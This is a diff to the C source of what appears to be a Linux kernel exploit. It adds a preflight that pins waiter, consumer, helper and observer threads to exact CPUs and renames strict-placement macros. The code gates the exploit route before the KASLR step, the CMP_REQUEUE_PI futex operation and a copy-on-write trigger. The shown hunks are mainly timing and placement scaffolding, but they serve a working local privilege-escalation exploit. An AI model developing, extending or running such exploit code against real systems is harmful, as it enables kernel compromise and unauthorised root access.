@@ -36,7 +36,13 @@ int memfd_leak;
 #define RMG_DIAG_CONSUMER_CORE CONSUMER_CORE
 #endif
 
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_PI_STRICT_PLACEMENT && \
+    (RMG_DIAG_WAITER_CORE != RMG_DIAG_COW_WAITER_CPU || \
+     RMG_DIAG_CONSUMER_CORE != RMG_DIAG_COW_CONSUMER_CPU)
+#error "strict PI placement role CPUs must match the PI waiter/consumer CPUs"
+#endif
+
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
 static unsigned long long rmg_diag_strict_affinity_mask64(
     const cpu_set_t *mask) {
   unsigned long long bits = 0;
@@ -121,6 +127,126 @@ static void rmg_diag_record_placement_error(int error) {
   int expected = 0;
   atomic_compare_exchange_strong(&route_placement_error, &expected, error);
 }
+
+#if RMG_DIAG_PI_STRICT_PLACEMENT
+struct rmg_diag_role_pin_probe {
+  int cpu;
+  const char *role;
+  int verified;
+  int error;
+};
+
+static void *rmg_diag_role_pin_probe_thread(void *arg) {
+  struct rmg_diag_role_pin_probe *probe = arg;
+  errno = 0;
+  probe->verified = rmg_diag_widen_and_pin_exact_cpu(probe->cpu,
+                                                      probe->role);
+  probe->error = probe->verified ? 0 : (errno ? errno : EINVAL);
+  return NULL;
+}
+
+static int rmg_diag_pi_role_preflight(void) {
+  cpu_set_t inherited, all_cpus, allowed, restored;
+  CPU_ZERO(&inherited);
+  memset(&all_cpus, 0xff, sizeof(all_cpus));
+  CPU_ZERO(&allowed);
+  CPU_ZERO(&restored);
+
+  errno = 0;
+  int inherited_ret = sched_getaffinity(0, sizeof(inherited), &inherited);
+  int inherited_errno = inherited_ret == 0 ? 0 : errno;
+  if (inherited_ret != 0) {
+    pr_warning("strict PI CPU preflight cannot read inherited mask errno=%d\n",
+               inherited_errno);
+    return 0;
+  }
+
+  errno = 0;
+  int widen_ret = sched_setaffinity(0, sizeof(all_cpus), &all_cpus);
+  int widen_errno = widen_ret == 0 ? 0 : errno;
+  errno = 0;
+  int allowed_ret = widen_ret == 0
+      ? sched_getaffinity(0, sizeof(allowed), &allowed) : -1;
+  int allowed_errno = allowed_ret == 0 ? 0 :
+                      widen_ret != 0 ? widen_errno : errno;
+  unsigned long long inherited_bits =
+      rmg_diag_strict_affinity_mask64(&inherited);
+  unsigned long long allowed_bits = allowed_ret == 0
+      ? rmg_diag_strict_affinity_mask64(&allowed) : 0;
+
+  struct rmg_diag_role_pin_probe probes[] = {
+      {RMG_DIAG_COW_WAITER_CPU, "preflight_waiter", 0, 0},
+      {RMG_DIAG_COW_OBSERVER_CPU, "preflight_observer", 0, 0},
+      {RMG_DIAG_COW_HELPER_CPU, "preflight_mprotect_helper", 0, 0},
+      {RMG_DIAG_COW_CONSUMER_CPU, "preflight_consumer", 0, 0},
+  };
+  int roles_allowed = allowed_ret == 0;
+  int role_tests_passed = allowed_ret == 0;
+  for (size_t i = 0; i < sizeof(probes) / sizeof(probes[0]); i++) {
+    int role_allowed = allowed_ret == 0 && probes[i].cpu >= 0 &&
+                       probes[i].cpu < CPU_SETSIZE &&
+                       CPU_ISSET(probes[i].cpu, &allowed);
+    if (!role_allowed) {
+      roles_allowed = 0;
+      role_tests_passed = 0;
+      pr_warning("RMG_PI_CPU_ROLE_PREFLIGHT role=%s cpu=%d allowed=%d\n",
+                 probes[i].role, probes[i].cpu, role_allowed);
+      continue;
+    }
+
+    pthread_t thread;
+    int create_ret = pthread_create(&thread, NULL,
+                                    rmg_diag_role_pin_probe_thread,
+                                    &probes[i]);
+    if (create_ret != 0) {
+      probes[i].error = create_ret;
+      role_tests_passed = 0;
+      pr_warning("RMG_PI_CPU_ROLE_PREFLIGHT role=%s cpu=%d "
+                 "create_errno=%d\n",
+                 probes[i].role, probes[i].cpu, create_ret);
+      continue;
+    }
+    int join_ret = pthread_join(thread, NULL);
+    if (join_ret != 0 || !probes[i].verified) {
+      if (join_ret != 0)
+        probes[i].error = join_ret;
+      role_tests_passed = 0;
+      pr_warning("RMG_PI_CPU_ROLE_PREFLIGHT role=%s cpu=%d "
+                 "verified=%d error=%d join=%d\n",
+                 probes[i].role, probes[i].cpu, probes[i].verified,
+                 probes[i].error, join_ret);
+    }
+  }
+
+  errno = 0;
+  int restore_ret = sched_setaffinity(0, sizeof(inherited), &inherited);
+  int restore_errno = restore_ret == 0 ? 0 : errno;
+  errno = 0;
+  int restored_ret = sched_getaffinity(0, sizeof(restored), &restored);
+  int restored_errno = restored_ret == 0 ? 0 : errno;
+  int restored_matches = restore_ret == 0 && restored_ret == 0;
+  if (restored_matches) {
+    for (int cpu = 0; cpu < CPU_SETSIZE; cpu++) {
+      if (CPU_ISSET(cpu, &inherited) != CPU_ISSET(cpu, &restored)) {
+        restored_matches = 0;
+        break;
+      }
+    }
+  }
+  unsigned long long restored_bits = restored_ret == 0
+      ? rmg_diag_strict_affinity_mask64(&restored) : 0;
+  int passed = allowed_ret == 0 && roles_allowed && role_tests_passed &&
+               restored_matches;
+  pr_info("RMG_PI_CPU_PREFLIGHT inherited=%016llx allowed=%016llx "
+          "allowed_errno=%d roles_allowed=%d role_tests=%d "
+          "restore=%d/%d verify=%d/%d restored=%016llx match=%d "
+          "pass=%d\n",
+          inherited_bits, allowed_bits, allowed_errno, roles_allowed,
+          role_tests_passed, restore_ret, restore_errno, restored_ret,
+          restored_errno, restored_bits, restored_matches, passed);
+  return passed;
+}
+#endif
 #endif
 
 #if RMG_DIAG_WAITER_CORE >= 0
@@ -238,7 +364,7 @@ static void ghost_usr1_handler(int sig) {
 
 void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   int selected_core = RMG_DIAG_COW_WAITER_CPU;
   int pin_ok = rmg_diag_pin_exact_cpu(selected_core, "waiter");
   int pin_errno = pin_ok ? 0 : (errno ? errno : EINVAL);
@@ -304,7 +430,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
 }
 
 #if defined(RMG_DIAG_COW_CONSUMER_AFFINITY) && \
-    RMG_DIAG_COW_CONSUMER_AFFINITY
+    RMG_DIAG_COW_CONSUMER_AFFINITY && !RMG_DIAG_STRICT_ROLE_PLACEMENT
 #if !defined(RMG_DIAG_COW_TRACE) || !RMG_DIAG_COW_TRACE || \
     !defined(RMG_DIAG_PASSIVE_COW_OBSERVER) || \
     !RMG_DIAG_PASSIVE_COW_OBSERVER || \
@@ -437,7 +563,7 @@ void *owner_thread(void *arg __attribute__((unused))) {
 
 void *consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   while (!atomic_load_explicit(&route_waiter_pin_ready,
                                memory_order_acquire)) {
     usleep(1000);
@@ -909,15 +1035,16 @@ void run_main_route_threads(void) {
   SYSCHK(pthread_create(&owner, NULL, owner_thread, NULL));
   SYSCHK(pthread_create(&consumer, NULL, consumer_thread, NULL));
 
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   while (!atomic_load_explicit(&route_waiter_pin_ready,
                                memory_order_acquire))
     __asm__ volatile("yield" ::: "memory");
   int waiter_pin_errno = atomic_load(&route_waiter_pin_errno);
   if (waiter_pin_errno != 0) {
-    pr_warning("strict COW placement rejected waiter errno=%d; stopping "
+    pr_warning("strict role placement rejected waiter errno=%d; stopping "
                "before CMP_REQUEUE_PI\n", waiter_pin_errno);
     rmg_diag_record_placement_error(waiter_pin_errno);
+    atomic_store(&route_done, 1);
     return;
   }
 
@@ -926,9 +1053,10 @@ void run_main_route_threads(void) {
     __asm__ volatile("yield" ::: "memory");
   int consumer_pin_errno = atomic_load(&route_consumer_pin_errno);
   if (consumer_pin_errno != 0) {
-    pr_warning("strict COW placement rejected consumer errno=%d; stopping "
+    pr_warning("strict role placement rejected consumer errno=%d; stopping "
                "before CMP_REQUEUE_PI\n", consumer_pin_errno);
     rmg_diag_record_placement_error(consumer_pin_errno);
+    atomic_store(&route_done, 1);
     return;
   }
 #endif
@@ -936,6 +1064,22 @@ void run_main_route_threads(void) {
   while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started)) {
     usleep(1000);
   }
+
+#if RMG_DIAG_PI_STRICT_PLACEMENT
+  if (!rmg_diag_pi_role_preflight()) {
+    pr_warning("strict PI role preflight failed; stopping before "
+               "CMP_REQUEUE_PI\n");
+    rmg_diag_record_placement_error(ENODEV);
+    atomic_store(&route_done, 1);
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-role-preflight-before-requeue-stop", 0, ENODEV);
+#endif
+    return;
+  }
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pi-role-preflight-before-requeue-pass", 0, 0);
+#endif
+#endif
 
   usleep(100000);
   errno = 0;
@@ -1288,7 +1432,7 @@ static int rmg_diag_cpu67_preflight(void) {
   }
   int strict_roles_allowed = 1;
   int strict_pin_tests = 1;
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   const int role_cpus[] = {
       RMG_DIAG_COW_WAITER_CPU,
       RMG_DIAG_COW_CONSUMER_CPU,
@@ -1352,7 +1496,7 @@ static int rmg_diag_cpu67_preflight(void) {
                "separate observer CPU; skipping before the exploit route\n");
     return 0;
   }
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   if (!strict_roles_allowed || !strict_pin_tests) {
     pr_warning("strict COW CPU preflight could not verify the assigned "
                "waiter/consumer/helper/observer CPUs; skipping before KASLR\n");
@@ -1369,6 +1513,19 @@ int run_exploit(int argc, char **argv) {
 
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("exploit-entry", getpid(), getuid());
+#endif
+
+#if RMG_DIAG_PI_STRICT_PLACEMENT
+  if (!rmg_diag_pi_role_preflight()) {
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-role-preflight-stop", 0, ENODEV);
+#endif
+    pr_warning("strict PI role preflight failed; stopping before KASLR\n");
+    return 42;
+  }
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("pi-role-preflight-pass", 0, 0);
+#endif
 #endif
 
 #if defined(RMG_DIAG_COW_REQUIRE_CPUS_67) && \
@@ -1394,7 +1551,7 @@ int run_exploit(int argc, char **argv) {
   return 42;
 #endif
 
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   SYSCHK(setenv("READINESS_PAUSE", "1", 1));
 #endif
 
@@ -1479,11 +1636,11 @@ int run_exploit(int argc, char **argv) {
     return 1;
   }
 
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   if (!rmg_diag_widen_and_pin_exact_cpu(RMG_DIAG_COW_WAITER_CPU,
                                          "route_waiter_parent")) {
     int placement_errno = errno ? errno : EINVAL;
-    pr_warning("strict COW placement could not pin the route thread; "
+    pr_warning("strict role placement could not pin the route thread; "
                "stopping before CMP_REQUEUE_PI errno=%d\n",
                placement_errno);
     return 42;
@@ -1510,7 +1667,7 @@ int run_exploit(int argc, char **argv) {
   /* This diagnostic must always use the readiness-pause route and must stop
    * before any alternate waiter32 or post-route exploit path. */
   run_main_route_threads();
-#elif RMG_DIAG_COW_STRICT_PLACEMENT
+#elif RMG_DIAG_STRICT_ROLE_PLACEMENT
   run_main_route_threads();
 #else
   /* Use the 32-bit compat socketcall overlay if WAITER32=1 is set,
@@ -1522,10 +1679,10 @@ int run_exploit(int argc, char **argv) {
 #endif
 #endif
 
-#if RMG_DIAG_COW_STRICT_PLACEMENT
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
   int placement_error = atomic_load(&route_placement_error);
   if (placement_error != 0) {
-    pr_warning("strict COW placement failed errno=%d; route stopped before "
+    pr_warning("strict role placement failed errno=%d; route stopped before "
                "the COW trigger\n", placement_error);
     return 42;
   }
